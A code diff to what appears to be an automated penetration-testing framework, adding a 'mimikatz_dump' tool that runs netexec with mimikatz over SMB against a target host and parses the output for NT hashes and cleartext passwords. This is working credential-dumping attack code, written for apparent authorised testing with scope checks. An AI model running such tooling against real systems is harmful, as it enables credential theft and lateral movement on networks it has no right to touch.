@@ -60,6 +60,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "nosqli_test": nosqli_test,
         "vhost_discovery": vhost_discovery,
         "upload_test": upload_test,
+        "mimikatz_dump": mimikatz_dump,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -967,6 +968,79 @@ def upload_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     if not executed:
         result.limitations.append("uploaded file was not confirmed to execute; this does not prove the upload is safe")
     return result
+
+
+_NT_HASH_RE = re.compile(r"([0-9a-fA-F]{32}):([0-9a-fA-F]{32})")
+_EMPTY_NT = "31d6cfe0d16ae931b73c59d7e0c089c0"
+
+
+def mimikatz_dump(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    password = intent.payload["password"]
+    argv = ["smb", host, "-u", intent.payload["username"], "-p", password]
+    if intent.payload.get("domain"):
+        argv += ["-d", intent.payload["domain"]]
+    argv += ["--exec-method", "smbexec", "-M", "mimikatz"]
+    result = ctx.run(Command(label="mimikatz_dump", tool="netexec", argv=argv, targets=[host],
+                             redact=[password],
+                             timeout=ctx.app.config.offensive.timeouts.get("mimikatz_dump", 180)),
+                     out_dir=out)
+    if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+        return result
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 1_000_000) + "\n" + ctx.read_text(result.stderr_path, 256_000)
+    hashes = _extract_nt_hashes(text)
+    creds = _extract_cleartext(text)
+    result.status = "ok"
+    for h in hashes:
+        result.assets.append(AssetCandidate("hash", f"hash:nt:{h['username'] or host}",
+                                            {"kind": "nt", "username": h["username"], "hash": h["hash"],
+                                             "host": host, "source": "mimikatz_dump"}, sensitive=True))
+    for c in creds:
+        result.assets.append(AssetCandidate("credential", f"credential:dump:{host}:{c['username']}",
+                                            {"username": c["username"], "password": c["password"], "host": host,
+                                             "source": "mimikatz_dump", "candidate": True, "valid": None},
+                                            sensitive=True))
+    result.facts.append(IntentFact("mimikatz.dump", {"host": host, "hashes": len(hashes), "cleartext": len(creds)},
+                                   "mimikatz_dump"))
+    result.summary = f"mimikatz dump on {host}: {len(hashes)} hash(es), {len(creds)} cleartext credential(s)"
+    result.sensitive = bool(hashes or creds)
+    result.artifacts = {"hashes": len(hashes), "cleartext": len(creds)}
+    if not hashes and not creds:
+        result.limitations.append("mimikatz produced no extractable hashes or credentials (needs elevated/admin access)")
+    return result
+
+
+def _extract_nt_hashes(text: str) -> list[dict]:
+    out = []
+    seen: set[str] = set()
+    for m in _NT_HASH_RE.finditer(text):
+        lm, nt = m.group(1).lower(), m.group(2).lower()
+        if nt == _EMPTY_NT:
+            continue
+        if nt in seen:
+            continue
+        seen.add(nt)
+        window = text[max(0, m.start() - 200):m.start()]
+        user = None
+        for um in re.finditer(r"(?i)\b(user(?:name)?|account|login)\s*[:=]\s*([A-Za-z0-9._@\\\-]{1,64})", window):
+            user = um.group(2)
+        out.append({"username": user, "hash": f"{lm}:{nt}"})
+    return out
+
+
+def _extract_cleartext(text: str) -> list[dict]:
+    out = []
+    seen: set[tuple] = set()
+    for m in re.finditer(r"(?i)\b(user(?:name)?|account|login)\s*[:=]\s*([A-Za-z0-9._@\\\-]{1,64})\s*[:=]\s*(\S{1,128})", text):
+        key = (m.group(2).lower(), m.group(3))
+        if key in seen:
+            continue
+        seen.add(key)
+        out.append({"username": m.group(2), "password": m.group(3)})
+    return out
 
 
 def cmd_injection_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
